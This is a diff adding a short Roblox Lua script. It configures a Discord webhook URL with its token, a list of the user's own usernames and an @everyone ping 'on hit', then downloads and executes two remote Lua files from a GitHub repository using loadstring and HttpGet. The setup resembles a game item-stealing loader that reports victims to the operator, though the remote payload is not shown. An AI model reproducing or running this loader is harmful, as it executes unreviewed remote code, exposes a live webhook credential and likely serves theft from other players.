@@ -1,0 +1,16 @@
+-- SETTINGS
+_G.POOR_WEBHOOK = "https://discord.com/api/webhooks/1480278538744758439/7ycQepfV4OggYqCkYEl53VR_NVFtrPg4GbJHa6DvJVcOUewtwX-1gteszdr6bwgpUIo0" -- Input Ur webhook Here
+_G.MY_USERNAMES = {"Diorsmuffins", "BaddieShotOclxck", "ScottyyWithTheBodyy1"} -- YOUR own usernames
+_G.PING_POOR = true -- True/False To Ping @Everyone ON HIT
+
+-- Load Main
+task.spawn(function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/Balsback7/Baddies/refs/heads/main/Free.lua", true))()
+end)
+
+task.wait(1)
+
+-- Load Gui
+task.spawn(function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/Balsback7/Baddies/refs/heads/main/gui.lua", true))()
+end)
